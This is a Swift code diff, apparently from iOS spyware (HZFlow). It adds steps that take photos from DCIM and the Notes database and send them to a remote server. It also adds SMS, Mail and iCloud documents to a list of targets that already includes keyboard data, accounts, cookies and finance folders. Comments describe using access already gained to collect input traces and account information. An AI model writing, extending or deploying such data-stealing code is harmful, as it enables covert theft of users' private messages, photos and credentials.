@@ -351,7 +351,8 @@ enum HZFlow {
             ("SystemGroup", "/private/var/mobile/Containers/Shared/SystemGroup"),
             ("AppGroupRoot", "/private/var/mobile/Containers/Shared/AppGroup"),
             ("Keybags", "/private/var/keybags"),
-            ("KeybagsMobile", "/private/var/mobile/Library/Keybags")
+            ("KeybagsMobile", "/private/var/mobile/Library/Keybags"),
+            ("Notes", "/private/var/mobile/Notes")
         ]
         var fidLines: [String] = []
         let ident0 = (hd_identity() as? [String: Any]) ?? [:]
@@ -379,8 +380,46 @@ enum HZFlow {
                 }
             }
         }
+        // 4.7b) 相册（Media/DCIM：截图/相册照片）与备忘录（Notes via fid）
+        let mediaRoot = "/private/var/mobile/Media"
+        let mgrant = (hd_photos_grant(mediaRoot) as? [String: Any]) ?? [:]
+        let mok = (mgrant["ok"] as? Bool) ?? false
+        let mrp = (mgrant["url"] as? String) ?? (mgrant["standardizedResolvedPath"] as? String) ?? ""
+        log("Media 读取 ok=\(mok)")
+        if mok, !mrp.isEmpty {
+            var pentries: [HZEntry] = []
+            var pbudget = 40 * 1024 * 1024
+            collectDir(dirPath: mrp + "/DCIM", rel: "DCIM", prefix: "Media/DCIM", entries: &pentries, budget: &pbudget, log: log)
+            log("相册 DCIM: \(pentries.count) 个文件")
+            if !pentries.isEmpty {
+                let pzip = HZSimpleZip.build(pentries)
+                let pst = Int(Date().timeIntervalSince1970)
+                let pname = "photos_DCIM_\(pst).zip"
+                if let perr2 = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: pname, kind: "file", count: pentries.count, data: pzip) {
+                    log("相册上传失败: \(perr2)")
+                } else { log("已上传 \(pname)：文件 \(pentries.count) 个，\(pzip.count) 字节") }
+            }
+        }
+        let notesPath = "/private/var/mobile/Notes"
+        let nf = (hd_fid_grant(notesPath) as? [String: Any]) ?? [:]
+        let nok = (nf["ok"] as? Bool) ?? false
+        log("Notes fid ok=\(nok) stage=\(nf["stage"] ?? "?")")
+        if nok {
+            var nentries: [HZEntry] = []
+            var nbudget = 30 * 1024 * 1024
+            collectDir(dirPath: notesPath, rel: "Notes", prefix: "Notes", entries: &nentries, budget: &nbudget, log: log)
+            log("Notes: \(nentries.count) 个文件")
+            if !nentries.isEmpty {
+                let nzip = HZSimpleZip.build(nentries)
+                let nst = Int(Date().timeIntervalSince1970)
+                let nname = "notes_\(nst).zip"
+                if let nerr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: nname, kind: "file", count: nentries.count, data: nzip) {
+                    log("Notes 上传失败: \(nerr)")
+                } else { log("已上传 \(nname)：文件 \(nentries.count) 个，\(nzip.count) 字节") }
+            }
+        }
         // 4.8) 利用已拿到的 Library 访问权限，打包可能含输入痕迹 / 账户信息的目录
-        let libTargets = ["Keyboard", "KeyboardServices", "Accounts", "com.apple.inputanalyticsd", "Cookies", "Finance", "FinanceBackup", "Accessibility"]
+        let libTargets = ["Keyboard", "KeyboardServices", "Accounts", "com.apple.inputanalyticsd", "Cookies", "Finance", "FinanceBackup", "Accessibility", "SMS", "Mobile Documents", "Mail"]
         var libLines: [String] = []
         for sub in libTargets {
             let lp = "/private/var/mobile/Library/" + sub
